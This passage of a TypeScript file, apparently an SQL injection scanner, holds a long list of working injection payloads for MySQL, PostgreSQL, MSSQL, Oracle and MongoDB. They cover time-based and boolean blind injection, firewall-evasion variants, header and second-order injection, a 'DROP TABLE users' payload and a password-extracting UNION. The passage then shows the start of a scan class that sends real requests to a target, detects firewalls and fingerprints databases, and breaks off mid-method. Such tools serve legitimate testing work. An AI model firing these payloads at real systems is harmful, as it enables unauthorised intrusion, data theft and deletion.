+   306→   306→  { id: 'TIME-MYSQL-002', payload: "' AND BENCHMARK(5000000,SHA1('test'))--", category: 'time-based', subcategory: 'benchmark', database: ['mysql', 'mariadb'], description: 'MySQL BENCHMARK delay', severity: 'high', wafBypass: false },
+   307→   307→  { id: 'TIME-MYSQL-003', payload: "'; SELECT SLEEP(5)--", category: 'time-based', subcategory: 'sleep-select', database: ['mysql', 'mariadb'], description: 'Stacked SLEEP', severity: 'high', wafBypass: false },
+   308→   308→  { id: 'TIME-MYSQL-004', payload: "' OR SLEEP(5)--", category: 'time-based', subcategory: 'or-sleep', database: ['mysql', 'mariadb'], description: 'OR with SLEEP', severity: 'high', wafBypass: false },
+   309→   309→  { id: 'TIME-MYSQL-005', payload: "1) AND SLEEP(5) AND (1=1", category: 'time-based', subcategory: 'sleep-paren', database: ['mysql', 'mariadb'], description: 'SLEEP with parentheses', severity: 'high', wafBypass: false },
+   310→   310→  { id: 'TIME-MYSQL-006', payload: "')) AND SLEEP(5) AND (('1'='1", category: 'time-based', subcategory: 'sleep-double-paren', database: ['mysql', 'mariadb'], description: 'Double paren SLEEP', severity: 'high', wafBypass: false },
+   311→   311→  { id: 'TIME-MYSQL-007', payload: "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--", category: 'time-based', subcategory: 'subselect-sleep', database: ['mysql', 'mariadb'], description: 'Subquery SLEEP', severity: 'high', wafBypass: false },
+   312→   312→  { id: 'TIME-MYSQL-008', payload: "' AND IF(1=1,SLEEP(5),0)--", category: 'time-based', subcategory: 'if-sleep', database: ['mysql', 'mariadb'], description: 'Conditional SLEEP', severity: 'high', wafBypass: false },
+   313→   313→  { id: 'TIME-MYSQL-009', payload: "' AND CASE WHEN 1=1 THEN SLEEP(5) ELSE 0 END--", category: 'time-based', subcategory: 'case-sleep', database: ['mysql', 'mariadb'], description: 'CASE WHEN SLEEP', severity: 'high', wafBypass: false },
+   314→   314→  { id: 'TIME-MYSQL-010', payload: "' RLIKE IF(1=1,SLEEP(5),0)--", category: 'time-based', subcategory: 'rlike-sleep', database: ['mysql', 'mariadb'], description: 'RLIKE conditional SLEEP', severity: 'high', wafBypass: false },
+   315→   315→
+   316→   316→  // PostgreSQL Time-Based
+   317→   317→  { id: 'TIME-PGSQL-001', payload: "' AND 1=(SELECT 1 FROM pg_sleep(5))--", category: 'time-based', subcategory: 'pg-sleep', database: ['postgresql'], description: 'PostgreSQL pg_sleep', severity: 'high', wafBypass: false },
+   318→   318→  { id: 'TIME-PGSQL-002', payload: "'; SELECT pg_sleep(5)--", category: 'time-based', subcategory: 'pg-sleep-stacked', database: ['postgresql'], description: 'Stacked pg_sleep', severity: 'high', wafBypass: false },
+   319→   319→  { id: 'TIME-PGSQL-003', payload: "' OR 1=(SELECT 1 FROM pg_sleep(5))--", category: 'time-based', subcategory: 'or-pg-sleep', database: ['postgresql'], description: 'OR with pg_sleep', severity: 'high', wafBypass: false },
+   320→   320→  { id: 'TIME-PGSQL-004', payload: "1) AND 1=(SELECT 1 FROM pg_sleep(5)) AND (1=1", category: 'time-based', subcategory: 'pg-sleep-paren', database: ['postgresql'], description: 'pg_sleep with parens', severity: 'high', wafBypass: false },
+   321→   321→  { id: 'TIME-PGSQL-005', payload: "' AND GENERATE_SERIES(1,1,pg_sleep(5))--", category: 'time-based', subcategory: 'generate-series', database: ['postgresql'], description: 'GENERATE_SERIES delay', severity: 'high', wafBypass: false },
+   322→   322→
+   323→   323→  // MSSQL Time-Based
+   324→   324→  { id: 'TIME-MSSQL-001', payload: "' WAITFOR DELAY '0:0:5'--", category: 'time-based', subcategory: 'waitfor-delay', database: ['mssql', 'sqlserver'], description: 'MSSQL WAITFOR DELAY', severity: 'high', wafBypass: false },
+   325→   325→  { id: 'TIME-MSSQL-002', payload: "'; WAITFOR DELAY '0:0:5'--", category: 'time-based', subcategory: 'waitfor-stacked', database: ['mssql', 'sqlserver'], description: 'Stacked WAITFOR', severity: 'high', wafBypass: false },
+   326→   326→  { id: 'TIME-MSSQL-003', payload: "' OR WAITFOR DELAY '0:0:5'--", category: 'time-based', subcategory: 'or-waitfor', database: ['mssql', 'sqlserver'], description: 'OR with WAITFOR', severity: 'high', wafBypass: false },
+   327→   327→  { id: 'TIME-MSSQL-004', payload: "1) WAITFOR DELAY '0:0:5' AND (1=1", category: 'time-based', subcategory: 'waitfor-paren', database: ['mssql', 'sqlserver'], description: 'WAITFOR with parens', severity: 'high', wafBypass: false },
+   328→   328→  { id: 'TIME-MSSQL-005', payload: "' AND 1=1; WAITFOR DELAY '0:0:5'--", category: 'time-based', subcategory: 'waitfor-concat', database: ['mssql', 'sqlserver'], description: 'Concatenated WAITFOR', severity: 'high', wafBypass: false },
+   329→   329→
+   330→   330→  // Oracle Time-Based
+   331→   331→  { id: 'TIME-ORACLE-001', payload: "' AND DBMS_PIPE.RECEIVE_MESSAGE('A',5)=NULL--", category: 'time-based', subcategory: 'dbms-pipe', database: ['oracle'], description: 'Oracle DBMS_PIPE delay', severity: 'high', wafBypass: false },
+   332→   332→  { id: 'TIME-ORACLE-002', payload: "'; EXEC DBMS_PIPE.RECEIVE_MESSAGE('A',5)--", category: 'time-based', subcategory: 'dbms-pipe-exec', database: ['oracle'], description: 'Exec DBMS_PIPE', severity: 'high', wafBypass: false },
+   333→   333→  { id: 'TIME-ORACLE-003', payload: "' OR DBMS_PIPE.RECEIVE_MESSAGE('A',5)=NULL--", category: 'time-based', subcategory: 'dbms-pipe-or', database: ['oracle'], description: 'OR DBMS_PIPE', severity: 'high', wafBypass: false },
+   334→   334→  { id: 'TIME-ORACLE-004', payload: "' AND CTXSYS.DRITHSX.SN(1,(SELECT DBMS_PIPE.RECEIVE_MESSAGE('A',5) FROM DUAL)) IS NOT NULL--", category: 'time-based', subcategory: 'ctxsys-pipe', database: ['oracle'], description: 'CTXSYS pipe delay', severity: 'high', wafBypass: false },
+   335→   335→  { id: 'TIME-ORACLE-005', payload: "' AND UTL_HTTP.request('http://127.0.0.1/')='X'||DBMS_PIPE.RECEIVE_MESSAGE('A',5)||'X'--", category: 'time-based', subcategory: 'utl-http-pipe', database: ['oracle'], description: 'UTL_HTTP + PIPE combo', severity: 'high', wafBypass: false },
+   336→   336→
+   337→   337→  // ==========================================================================
+   338→   338→  // BOOLEAN-BASED BLIND SQL INJECTION PAYLOADS
+   339→   339→  // ==========================================================================
+   340→   340→
+   341→   341→  // MySQL Boolean-Based
+   342→   342→  { id: 'BOOL-MYSQL-001', payload: "' AND 1=1--", category: 'boolean-based', subcategory: 'and-true', database: ['mysql', 'mariadb'], description: 'AND true condition', severity: 'high', wafBypass: false },
+   343→   343→  { id: 'BOOL-MYSQL-002', payload: "' AND 1=2--", category: 'boolean-based', subcategory: 'and-false', database: ['mysql', 'mariadb'], description: 'AND false condition', severity: 'high', wafBypass: false },
+   344→   344→  { id: 'BOOL-MYSQL-003', payload: "' AND '1'='1", category: 'boolean-based', subcategory: 'string-true', database: ['mysql', 'mariadb'], description: 'String true', severity: 'high', wafBypass: false },
+   345→   345→  { id: 'BOOL-MYSQL-004', payload: "' AND '1'='2", category: 'boolean-based', subcategory: 'string-false', database: ['mysql', 'mariadb'], description: 'String false', severity: 'high', wafBypass: false },
+   346→   346→  { id: 'BOOL-MYSQL-005', payload: "' OR 1=1 LIMIT 1--", category: 'boolean-based', subcategory: 'or-limit', database: ['mysql', 'mariadb'], description: 'OR with LIMIT', severity: 'high', wafBypass: false },
+   347→   347→  { id: 'BOOL-MYSQL-006', payload: "1 AND 1=1", category: 'boolean-based', subcategory: 'numeric-and-true', database: ['mysql', 'mariadb'], description: 'Numeric AND true', severity: 'high', wafBypass: false },
+   348→   348→  { id: 'BOOL-MYSQL-007', payload: "1 AND 1=2", category: 'boolean-based', subcategory: 'numeric-and-false', database: ['mysql', 'mariadb'], description: 'Numeric AND false', severity: 'high', wafBypass: false },
+   349→   349→  { id: 'BOOL-MYSQL-008', payload: "' AND ASCII(SUBSTRING(version(),1,1))>48--", category: 'boolean-based', subcategory: 'ascii-check', database: ['mysql', 'mariadb'], description: 'ASCII character check', severity: 'high', wafBypass: false },
+   350→   350→  { id: 'BOOL-MYSQL-009', payload: "' AND (SELECT COUNT(*) FROM users)>0--", category: 'boolean-based', subcategory: 'count-check', database: ['mysql', 'mariadb'], description: 'Table count check', severity: 'high', wafBypass: false },
+   351→   351→  { id: 'BOOL-MYSQL-010', payload: "' AND LENGTH(database())>0--", category: 'boolean-based', subcategory: 'length-check', database: ['mysql', 'mariadb'], description: 'Database length check', severity: 'high', wafBypass: false },
+   352→   352→
+   353→   353→  // PostgreSQL Boolean-Based
+   354→   354→  { id: 'BOOL-PGSQL-001', payload: "' AND 1=1--", category: 'boolean-based', subcategory: 'and-true', database: ['postgresql'], description: 'PG AND true', severity: 'high', wafBypass: false },
+   355→   355→  { id: 'BOOL-PGSQL-002', payload: "' AND 1=2--", category: 'boolean-based', subcategory: 'and-false', database: ['postgresql'], description: 'PG AND false', severity: 'high', wafBypass: false },
+   356→   356→  { id: 'BOOL-PGSQL-003', payload: "' AND (SELECT 1)=1--", category: 'boolean-based', subcategory: 'subselect-true', database: ['postgresql'], description: 'Subselect true', severity: 'high', wafBypass: false },
+   357→   357→  { id: 'BOOL-PGSQL-004', payload: "' AND (SELECT 1)=2--", category: 'boolean-based', subcategory: 'subselect-false', database: ['postgresql'], description: 'Subselect false', severity: 'high', wafBypass: false },
+   358→   358→  { id: 'BOOL-PGSQL-005', payload: "' AND current_database() IS NOT NULL--", category: 'boolean-based', subcategory: 'db-check', database: ['postgresql'], description: 'Database exists check', severity: 'high', wafBypass: false },
+   359→   359→
+   360→   360→  // MSSQL Boolean-Based
+   361→   361→  { id: 'BOOL-MSSQL-001', payload: "' AND 1=1--", category: 'boolean-based', subcategory: 'and-true', database: ['mssql', 'sqlserver'], description: 'MSSQL AND true', severity: 'high', wafBypass: false },
+   362→   362→  { id: 'BOOL-MSSQL-002', payload: "' AND 1=2--", category: 'boolean-based', subcategory: 'and-false', database: ['mssql', 'sqlserver'], description: 'MSSQL AND false', severity: 'high', wafBypass: false },
+   363→   363→  { id: 'BOOL-MSSQL-003', payload: "' AND IS_SRVROLEMEMBER('sysadmin')=1--", category: 'boolean-based', subcategory: 'role-check', database: ['mssql', 'sqlserver'], description: 'Sysadmin role check', severity: 'high', wafBypass: false },
+   364→   364→  { id: 'BOOL-MSSQL-004', payload: "' AND 1=CONVERT(int,DB_NAME())--", category: 'boolean-based', subcategory: 'convert-db', database: ['mssql', 'sqlserver'], description: 'DB_NAME conversion', severity: 'high', wafBypass: false },
+   365→   365→
+   366→   366→  // ==========================================================================
+   367→   367→  // WAF BYPASS PAYLOADS
+   368→   368→  // ==========================================================================
+   369→   369→
+   370→   370→  { id: 'WAF-001', payload: "' /*!50000OR*/ 1=1--", category: 'waf-bypass', subcategory: 'mysql-comment', database: ['mysql', 'mariadb'], description: 'MySQL version comment bypass', severity: 'critical', wafBypass: true },
+   371→   371→  { id: 'WAF-002', payload: "'/**/OR/**/1=1--", category: 'waf-bypass', subcategory: 'space-comment', database: ['all'], description: 'Comment space replacement', severity: 'critical', wafBypass: true },
+   372→   372→  { id: 'WAF-003', payload: "'%20OR%201=1--", category: 'waf-bypass', subcategory: 'url-encoded', database: ['all'], description: 'URL encoded space', severity: 'critical', wafBypass: true },
+   373→   373→  { id: 'WAF-004', payload: "'%09OR%091=1--", category: 'waf-bypass', subcategory: 'tab-space', database: ['all'], description: 'Tab instead of space', severity: 'critical', wafBypass: true },
+   374→   374→  { id: 'WAF-005', payload: "'%0BOR%0B1=1--", category: 'waf-bypass', subcategory: 'vertical-tab', database: ['all'], description: 'Vertical tab space', severity: 'critical', wafBypass: true },
+   375→   375→  { id: 'WAF-006', payload: "'%0DOR%0D1=1--", category: 'waf-bypass', subcategory: 'carriage-return', database: ['all'], description: 'Carriage return space', severity: 'critical', wafBypass: true },
+   376→   376→  { id: 'WAF-007', payload: "'%0AOR%0A1=1--", category: 'waf-bypass', subcategory: 'newline', database: ['all'], description: 'Newline space', severity: 'critical', wafBypass: true },
+   377→   377→  { id: 'WAF-008', payload: "'||'OR'||'1'='1", category: 'waf-bypass', subcategory: 'concat-operator', database: ['oracle', 'postgresql', 'sqlite'], description: 'Concatenation operator', severity: 'critical', wafBypass: true },
+   378→   378→  { id: 'WAF-009', payload: "' oOr 1=1--", category: 'waf-bypass', subcategory: 'mixed-case', database: ['all'], description: 'Mixed case keywords', severity: 'critical', wafBypass: true },
+   379→   379→  { id: 'WAF-010', payload: "' Or 1=1--", category: 'waf-bypass', subcategory: 'capitalized', database: ['all'], description: 'Capitalized keyword', severity: 'critical', wafBypass: true },
+   380→   380→  { id: 'WAF-011', payload: "'/*!0UNION*//*!0SELECT*/NULL--", category: 'waf-bypass', subcategory: 'union-comment', database: ['mysql', 'mariadb'], description: 'UNION comment bypass', severity: 'critical', wafBypass: true },
+   381→   381→  { id: 'WAF-012', payload: "' uniOn selEct @@version--", category: 'waf-bypass', subcategory: 'mixed-case-union', database: ['mysql', 'mariadb'], description: 'Mixed case UNION', severity: 'critical', wafBypass: true },
+   382→   382→  { id: 'WAF-013', payload: "' AND 1 LIKE 1--", category: 'waf-bypass', subcategory: 'like-equals', database: ['all'], description: 'LIKE代替等号', severity: 'high', wafBypass: true },
+   383→   383→  { id: 'WAF-014', payload: "' AND 1 BETWEEN 1 AND 1--", category: 'waf-bypass', subcategory: 'between', database: ['all'], description: 'BETWEEN代替等号', severity: 'high', wafBypass: true },
+   384→   384→  { id: 'WAF-015', payload: "' AND 1 IN (1)--", category: 'waf-bypass', subcategory: 'in-clause', database: ['all'], description: 'IN clause代替等号', severity: 'high', wafBypass: true },
+   385→   385→  { id: 'WAF-016', payload: "' AND 1 NOT IN (2)--", category: 'waf-bypass', subcategory: 'not-in', database: ['all'], description: 'NOT IN clause', severity: 'high', wafBypass: true },
+   386→   386→  { id: 'WAF-017', payload: "' AND 1>0--", category: 'waf-bypass', subcategory: 'greater-than', database: ['all'], description: '大于号代替等号', severity: 'high', wafBypass: true },
+   387→   387→  { id: 'WAF-018', payload: "' AND 1<2--", category: 'waf-bypass', subcategory: 'less-than', database: ['all'], description: '小于号代替等号', severity: 'high', wafBypass: true },
+   388→   388→  { id: 'WAF-019', payload: "' AND 1<>2--", category: 'waf-bypass', subcategory: 'not-equal', database: ['all'], description: '不等于号', severity: 'high', wafBypass: true },
+   389→   389→  { id: 'WAF-020', payload: "' AND 1^0--", category: 'waf-bypass', subcategory: 'xor', database: ['mysql', 'mariadb'], description: 'XOR运算符', severity: 'high', wafBypass: true },
+   390→   390→  { id: 'WAF-021', payload: "' AND 1%1=1--", category: 'waf-bypass', subcategory: 'modulo', database: ['all'], description: '模运算符', severity: 'high', wafBypass: true },
+   391→   391→  { id: 'WAF-022', payload: "' AND 1&1=1--", category: 'waf-bypass', subcategory: 'bitwise-and', database: ['all'], description: '位与运算符', severity: 'high', wafBypass: true },
+   392→   392→  { id: 'WAF-023', payload: "' AND 1|0=1--", category: 'waf-bypass', subcategory: 'bitwise-or', database: ['all'], description: '位或运算符', severity: 'high', wafBypass: true },
+   393→   393→  { id: 'WAF-024', payload: "' AND~~1=1--", category: 'waf-bypass', subcategory: 'double-not', database: ['postgresql'], description: '双重NOT运算符', severity: 'high', wafBypass: true },
+   394→   394→  { id: 'WAF-025', payload: "' AND 1 REGEXP 1--", category: 'waf-bypass', subcategory: 'regexp', database: ['mysql', 'mariadb'], description: 'REGEXP运算符', severity: 'high', wafBypass: true },
+   395→   395→  { id: 'WAF-026', payload: "' AND 1 RLIKE 1--", category: 'waf-bypass', subcategory: 'rlike', database: ['mysql', 'mariadb'], description: 'RLIKE运算符', severity: 'high', wafBypass: true },
+   396→   396→  { id: 'WAF-027', payload: "' AND 1 CONCAT 1--", category: 'waf-bypass', subcategory: 'concat-keyword', database: ['mysql', 'mariadb'], description: 'CONCAT关键字混淆', severity: 'high', wafBypass: true },
+   397→   397→  { id: 'WAF-028', payload: "' AND 1 DIV 1=1--", category: 'waf-bypass', subcategory: 'div', database: ['mysql', 'mariadb'], description: 'DIV除法运算符', severity: 'high', wafBypass: true },
+   398→   398→  { id: 'WAF-029', payload: "' AND 1 IS TRUE--", category: 'waf-bypass', subcategory: 'is-true', database: ['all'], description: 'IS TRUE判断', severity: 'high', wafBypass: true },
+   399→   399→  { id: 'WAF-030', payload: "' AND 1 IS NOT FALSE--", category: 'waf-bypass', subcategory: 'is-not-false', database: ['all'], description: 'IS NOT FALSE判断', severity: 'high', wafBypass: true },
+   400→   400→  { id: 'WAF-031', payload: "' AND 1 IS NULL OR 1=1--", category: 'waf-bypass', subcategory: 'is-null', database: ['all'], description: 'IS NULL判断', severity: 'high', wafBypass: true },
+   401→   401→  { id: 'WAF-032', payload: "' AND NULL IS NULL--", category: 'waf-bypass', subcategory: 'null-is-null', database: ['all'], description: 'NULL比较', severity: 'high', wafBypass: true },
+   402→   402→  { id: 'WAF-033', payload: "' AND ''=''--", category: 'waf-bypass', subcategory: 'empty-string', database: ['all'], description: '空字符串比较', severity: 'high', wafBypass: true },
+   403→   403→  { id: 'WAF-034', payload: "' AND 'a'!='b'--", category: 'waf-bypass', subcategory: 'not-equal-str', database: ['all'], description: '字符串不等比较', severity: 'high', wafBypass: true },
+   404→   404→  { id: 'WAF-035', payload: "' AND 'abc' LIKE 'abc'--", category: 'waf-bypass', subcategory: 'like-match', database: ['all'], description: 'LIKE匹配', severity: 'high', wafBypass: true },
+   405→   405→  { id: 'WAF-036', payload: "' AND 'abc' NOT LIKE 'xyz'--", category: 'waf-bypass', subcategory: 'not-like', database: ['all'], description: 'NOT LIKE匹配', severity: 'high', wafBypass: true },
+   406→   406→  { id: 'WAF-037', payload: "' AND SUBSTR('abc',1,1)='a'--", category: 'waf-bypass', subcategory: 'substr', database: ['all'], description: 'SUBSTR函数', severity: 'high', wafBypass: true },
+   407→   407→  { id: 'WAF-038', payload: "' AND MID('abc',1,1)='a'--", category: 'waf-bypass', subcategory: 'mid', database: ['mysql', 'mariadb'], description: 'MID函数', severity: 'high', wafBypass: true },
+   408→   408→  { id: 'WAF-039', payload: "' AND LEFT('ab',1)='a'--", category: 'waf-bypass', subcategory: 'left', database: ['mysql', 'mariadb'], description: 'LEFT函数', severity: 'high', wafBypass: true },
+   409→   409→  { id: 'WAF-040', payload: "' AND RIGHT('ab',1)='b'--", category: 'waf-bypass', subcategory: 'right', database: ['mysql', 'mariadb'], description: 'RIGHT函数', severity: 'high', wafBypass: true },
+   410→   410→  { id: 'WAF-041', payload: "' AND LOCATE('a','abc')=1--", category: 'waf-bypass', subcategory: 'locate', database: ['mysql', 'mariadb'], description: 'LOCATE函数', severity: 'high', wafBypass: true },
+   411→   411→  { id: 'WAF-042', payload: "' AND POSITION('a' IN 'abc')=1--", category: 'waf-bypass', subcategory: 'position', database: ['all'], description: 'POSITION函数', severity: 'high', wafBypass: true },
+   412→   412→  { id: 'WAF-043', payload: "' AND EXTRACT(YEAR FROM NOW())>2020--", category: 'waf-bypass', subcategory: 'extract', database: ['mysql', 'mariadb'], description: 'EXTRACT函数', severity: 'high', wafBypass: true },
+   413→   413→  { id: 'WAF-044', payload: "' AND DATEPART(year,GETDATE())>2020--", category: 'waf-bypass', subcategory: 'datepart', database: ['mssql'], description: 'DATEPART函数', severity: 'high', wafBypass: true },
+   414→   414→  { id: 'WAF-045', payload: "' AND TO_CHAR(sysdate,'YYYY')>'2020'--", category: 'waf-bypass', subcategory: 'to-char', database: ['oracle'], description: 'TO_CHAR函数', severity: 'high', wafBypass: true },
+   415→   415→  { id: 'WAF-046', payload: "' AND CAST(1 AS INT)=1--", category: 'waf-bypass', subcategory: 'cast', database: ['all'], description: 'CAST转换', severity: 'high', wafBypass: true },
+   416→   416→  { id: 'WAF-047', payload: "' AND CONVERT(varchar,1)='1'--", category: 'waf-bypass', subcategory: 'convert', database: ['mssql'], description: 'CONVERT转换', severity: 'high', wafBypass: true },
+   417→   417→  { id: 'WAF-048', payload: "' AND COALESCE(1,0)=1--", category: 'waf-bypass', subcategory: 'coalesce', database: ['all'], description: 'COALESCE函数', severity: 'high', wafBypass: true },
+   418→   418→  { id: 'WAF-049', payload: "' AND IIF(1=1,1,0)=1--", category: 'waf-bypass', subcategory: 'iif', database: ['mssql'], description: 'IIF条件函数', severity: 'high', wafBypass: true },
+   419→   419→  { id: 'WAF-050', payload: "' AND CHOOSE(1,1,0)=1--", category: 'waf-bypass', subcategory: 'choose', database: ['mssql'], description: 'CHOOSE选择函数', severity: 'high', wafBypass: true },
+   420→   420→
+   421→   421→  // ==========================================================================
+   422→   422→  // HEADER-BASED SQL INJECTION PAYLOADS
+   423→   423→  // ==========================================================================
+   424→   424→
+   425→   425→  { id: 'HDR-001', payload: "' OR 1=1--", category: 'header-based', subcategory: 'user-agent', database: ['all'], description: 'User-Agent injection', severity: 'high', wafBypass: false },
+   426→   426→  { id: 'HDR-002', payload: "' OR 1=1--", category: 'header-based', subcategory: 'referer', database: ['all'], description: 'Referer injection', severity: 'high', wafBypass: false },
+   427→   427→  { id: 'HDR-003', payload: "' OR 1=1--", category: 'header-based', subcategory: 'cookie', database: ['all'], description: 'Cookie injection', severity: 'high', wafBypass: false },
+   428→   428→  { id: 'HDR-004', payload: "' OR 1=1--", category: 'header-based', subcategory: 'x-forwarded-for', database: ['all'], description: 'X-Forwarded-For injection', severity: 'high', wafBypass: false },
+   429→   429→  { id: 'HDR-005', payload: "' OR 1=1--", category: 'header-based', subcategory: 'x-original-url', database: ['all'], description: 'X-Original-URL injection', severity: 'high', wafBypass: false },
+   430→   430→  { id: 'HDR-006', payload: "' UNION SELECT NULL--", category: 'header-based', subcategory: 'user-agent-union', database: ['all'], description: 'UA UNION injection', severity: 'high', wafBypass: false },
+   431→   431→  { id: 'HDR-007', payload: "' UNION SELECT NULL--", category: 'header-based', subcategory: 'referer-union', database: ['all'], description: 'Referer UNION injection', severity: 'high', wafBypass: false },
+   432→   432→  { id: 'HDR-008', payload: "' AND SLEEP(5)--", category: 'header-based', subcategory: 'cookie-time', database: ['all'], description: 'Cookie time-based', severity: 'high', wafBypass: false },
+   433→   433→  { id: 'HDR-009', payload: "' AND 1=1--", category: 'header-based', subcategory: 'host-header', database: ['all'], description: 'Host header injection', severity: 'high', wafBypass: false },
+   434→   434→  { id: 'HDR-010', payload: "' AND 1=1--", category: 'header-based', subcategory: 'accept-language', database: ['all'], description: 'Accept-Language injection', severity: 'high', wafBypass: false },
+   435→   435→
+   436→   436→  // ==========================================================================
+   437→   437→  // SECOND-ORDER SQL INJECTION PAYLOADS
+   438→   438→  // ==========================================================================
+   439→   439→
+   440→   440→  { id: 'SO-001', payload: "'); DROP TABLE users; --", category: 'second-order', subcategory: 'stored-drop', database: ['mysql', 'mariadb'], description: 'Stored deletion payload', severity: 'critical', wafBypass: false },
+   441→   441→  { id: 'SO-002', payload: "'; INSERT INTO logs VALUES('test'); --", category: 'second-order', subcategory: 'stored-insert', database: ['mysql', 'mariadb'], description: 'Stored insert payload', severity: 'critical', wafBypass: false },
+   442→   442→  { id: 'SO-003', payload: "' OR 1=1/*", category: 'second-order', subcategory: 'stored-or', database: ['all'], description: 'Stored OR payload', severity: 'critical', wafBypass: false },
+   443→   443→  { id: 'SO-004', payload: "admin'--", category: 'second-order', subcategory: 'stored-auth', database: ['all'], description: 'Stored auth bypass', severity: 'critical', wafBypass: false },
+   444→   444→  { id: 'SO-005', payload: "' UNION SELECT password FROM users WHERE username='admin'--", category: 'second-order', subcategory: 'stored-union', database: ['all'], description: 'Stored UNION payload', severity: 'critical', wafBypass: false },
+   445→   445→
+   446→   446→  // ==========================================================================
+   447→   447→  // NOSQL INJECTION PAYLOADS (Bonus)
+   448→   448→  // ==========================================================================
+   449→   449→
+   450→   450→  { id: 'NOSQL-001', payload: '{"$ne": ""}', category: 'nosql', subcategory: 'ne', database: ['mongodb'], description: '$ne operator', severity: 'critical', wafBypass: false },
+   451→   451→  { id: 'NOSQL-002', payload: '{"$gt": ""}', category: 'nosql', subcategory: 'gt', database: ['mongodb'], description: '$gt operator', severity: 'critical', wafBypass: false },
+   452→   452→  { id: 'NOSQL-003', payload: '{"$where": "true"}', category: 'nosql', subcategory: 'where', database: ['mongodb'], description: '$where injection', severity: 'critical', wafBypass: false },
+   453→   453→  { id: 'NOSQL-004', payload: '{"$regex": ".*"}', category: 'nosql', subcategory: 'regex', database: ['mongodb'], description: '$regex operator', severity: 'high', wafBypass: false },
+   454→   454→  { id: 'NOSQL-005', payload: '{"$expr": {"$eq": [1,1]}}', category: 'nosql', subcategory: 'expr', database: ['mongodb'], description: '$expr operator', severity: 'high', wafBypass: false },
+   455→   455→  { id: 'NOSQL-006', payload: '1;return true;//', category: 'nosql', subcategory: 'js-injection', database: ['mongodb'], description: 'JavaScript injection', severity: 'critical', wafBypass: false },
+   456→   456→  { id: 'NOSQL-007', payload: '{"username": {"$nin": []}}', category: 'nosql', subcategory: 'nin', database: ['mongodb'], description: '$nin operator', severity: 'high', wafBypass: false },
+   457→   457→  { id: 'NOSQL-008', payload: '{"$or": [{"a":1},{"a":1}]}', category: 'nosql', subcategory: 'or-array', database: ['mongodb'], description: '$or array injection', severity: 'high', wafBypass: false },
+   458→   458→];
+   459→   459→
+   460→   460→// Complete payload list combining all categories
+   461→   461→const COMPLETE_PAYLOADS: Payload[] = [...SQLI_PAYLOADS];
+   462→   462→
+   463→   463→// ============================================================================
+   464→   464→// Production-Ready SQL Injection Scanner Class
+   465→   465→// ============================================================================
+   466→   466→
+   467→   467→class SQLInjectionScanner {
+   468→   468→  private timeout: number;
+   469→   469→  private concurrency: number;
+   470→   470→  private requestLog: RequestLog[];
+   471→   471→  private rateLimitDelay: number;
+   472→   472→  private lastRequestTime: number;
+   473→   473→  private activeScans: Map<string, ScanProgress>;
+   474→   474→
+   475→   475→  constructor(timeout: number = 10000, concurrency: number = 5) {
+   476→   476→    this.timeout = timeout;
+   477→   477→    this.concurrency = concurrency;
+   478→   478→    this.requestLog = [];
+   479→   479→    this.rateLimitDelay = 100; // 100ms between requests default
+   480→   480→    this.lastRequestTime = 0;
+   481→   481→    this.activeScans = new Map();
+   482→   482→  }
+   483→   483→
+   484→   484→  /**
+   485→   485→   * Main scan method - performs comprehensive SQL injection testing with REAL HTTP requests
+   486→   486→   */
+   487→   487→  async scan(request: ScanRequest): Promise<ScanResult> {
+   488→   488→    const startTime = Date.now();
+   489→   489→    const scanId = `scan-${Date.now()}`;
+   490→   490→    const vulnerabilities: RealVulnerability[] = [];
+   491→   491→    
+   492→   492→    try {
+   493→   493→      const url = new URL(request.target);
+   494→   494→      
+   495→   495→      // Initialize progress tracking
+   496→   496→      this.activeScans.set(scanId, {
+   497→   497→        stage: 'initializing',
+   498→   498→        currentParameter: '',
+   499→   499→        parametersTested: 0,
+   500→   500→        totalParameters: 0,
+   501→   501→        payloadsTested: 0,
+   502→   502→        totalPayloads: 0,
+   503→   503→        percentage: 0
+   504→   504→      });
+   505→   505→
+   506→   506→      console.log(`[${scanId}] Starting real scan: ${request.target}`);
+   507→   507→      
+   508→   508→      // Step 1: Check if target is reachable
+   509→   509→      console.log(`[${scanId}] Checking target reachability...`);
+   510→   510→      const reachable = await this.checkTargetReachable(url.toString());
+   511→   511→      
+   512→   512→      if (!reachable) {
+   513→   513→        console.log(`[${scanId}] Target is NOT reachable`);
+   514→   514→        return {
+   515→   515→          success: false,
+   516→   516→          target: request.target,
+   517→   517→          timestamp: new Date().toISOString(),
+   518→   518→          duration: Date.now() - startTime,
+   519→   519→          vulnerabilities: [],
+   520→   520→          summary: { totalVulns: 0, critical: 0, high: 0, medium: 0, low: 0 },
+   521→   521→          scannedParameters: 0,
+   522→   522→          testedPayloads: 0,
+   523→   523→          totalRequests: this.requestLog.length,
+   524→   524→          targetReachable: false,
+   525→   525→          error: 'Target is unreachable. Please verify the URL is correct and the server is responding.'
+   526→   526→        };
+   527→   527→      }
+   528→   528→      
+   529→   529→      console.log(`[${scanId}] Target is reachable`);
+   530→   530→      
+   531→   531→      // Step 2: Detect WAF presence
+   532→   532→      let wafDetected = false;
+   533→   533→      let wafName: string | undefined;
+   534→   534→      console.log(`[${scanId}] Checking for WAF...`);
+   535→   535→      
+   536→   536→      const wafCheckResponse = await this.sendRealRequest(url.toString(), 'GET');
+   537→   537→      const wafDetection = this.detectWAF(wafCheckResponse.body || '', wafCheckResponse.headers);
+   538→   538→      
+   539→   539→      if (wafDetected = wafDetection.detected) {
+   540→   540→        wafName = wafDetection.name;
+   541→   541→        console.log(`[${scanId}] WAF detected: ${wafName}`);
+   542→   542→      }
+   543→   543→
+   544→   544→      // Update progress
+   545→   545→      this.updateProgress(scanId, 'fingerprinting', '', 0, 0, 0);
+   546→   546→
+   547→   547→      // Step 3: Database fingerprinting using real error triggering
+   548→   548→      let databaseFingerprint: string | undefined;
+   549→   549→      console.log(`[${scanId}] Attempting database fingerprinting...`);
+   550→   550→      databaseFingerprint = await this.fingerprintDatabaseReal(url);
+   551→   551→      if (databaseFingerprint) {
+   552→   552→        console.log(`[${scanId}] Database fingerprinted: ${databaseFingerprint}`);
+   553→   553→      }
+   554→   554→
+   555→   555→      // Step 4: Extract parameters to test
+   556→   556→      const paramsToTest = this.extractParameters(url, request.params);
+   557→   557→      console.log(`[${scanId}] Found ${paramsToTest.length} parameters to test`);
+   558→   558→      
+   559→   559→      if (paramsToTest.length === 0) {
+   560→   560→        // Try to extract form inputs from HTML
+   561→   561→        console.log(`[${scanId}] No URL parameters found, checking for forms...`);
+   562→   562→        const formParams = await this.extractFormInputs(url.toString());
+   563→   563→        paramsToTest.push(...formParams);
